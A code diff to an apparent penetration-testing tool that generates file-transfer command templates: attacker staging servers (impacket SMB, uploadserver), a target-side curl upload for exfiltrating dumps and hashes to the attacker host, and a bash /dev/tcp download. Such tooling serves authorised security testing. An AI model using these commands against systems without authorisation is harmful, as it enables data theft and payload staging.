@@ -52,7 +52,7 @@ export function generateFileTransferMethods(opts: FileTransferOptions): FileTran
   const wUser = winDoubleQuote((user ?? '').trim() || 'kali');
   const wSafeFile = `"${safeFile}"`;
   const wUncFile = `"\\\\${lhost}\\tools\\${safeFile}"`;
-  const wUncDest = `"C:\\temp\\${safeFile}"`;
+  const wUncDest = `"C:\\Windows\\Temp\\${safeFile}"`;
 
   return [
     // --- Attacker Staging Servers ---
@@ -70,15 +70,15 @@ export function generateFileTransferMethods(opts: FileTransferOptions): FileTran
       category: 'server',
       title: 'Impacket SMB Server (SMB2)',
       description: `Host local directory as SMB share "tools" with SMB2 enabled.`,
-      commandTemplate: `impacket-smbserver tools "$(pwd)" -smb2support -username ${qUser} -password ${qCred}`,
+      commandTemplate: `sudo impacket-smbserver tools "$(pwd)" -smb2support -username ${qUser} -password ${qCred}`,
     },
     {
       id: 'srv-upload-py',
       os: 'server',
       category: 'server',
       title: 'Python Upload Receiver (uploadserver)',
-      description: `Accept HTTP POST uploads from targets (e.g. exfiltrating dumps/hashes).`,
-      commandTemplate: `python3 -m uploadserver ${portNum}`,
+      description: `Accept file uploads from targets (e.g. dumps and hashes) on port 8008, next to the web server. Upload from the target with: curl -F files=@<file> http://${lhost}:8008/upload`,
+      commandTemplate: `python3 -m uploadserver 8008`,
     },
     {
       id: 'srv-ftp-py',
@@ -169,8 +169,8 @@ export function generateFileTransferMethods(opts: FileTransferOptions): FileTran
       os: 'linux',
       category: 'download',
       title: 'Bash /dev/tcp Raw Socket Transfer',
-      description: `Living-off-the-land HTTP download using pure bash sockets without curl/wget.`,
-      commandTemplate: `exec 3<>/dev/tcp/${lhost}/${portNum}; echo -e "GET /${encodedFile} HTTP/1.0\\r\\n\\r\\n" >&3; cat <&3 > ${qTmpFile}`,
+      description: `HTTP download with plain bash when curl and wget are missing. Skips the response headers so only the file is saved.`,
+      commandTemplate: `exec 3<>/dev/tcp/${lhost}/${portNum}; printf 'GET /${encodedFile} HTTP/1.0\\r\\n\\r\\n' >&3; while IFS= read -r l <&3 && [ "$l" != $'\\r' ]; do :; done; cat <&3 > ${qTmpFile}; exec 3<&-`,
     },
     {
       id: 'lin-nc-rx',
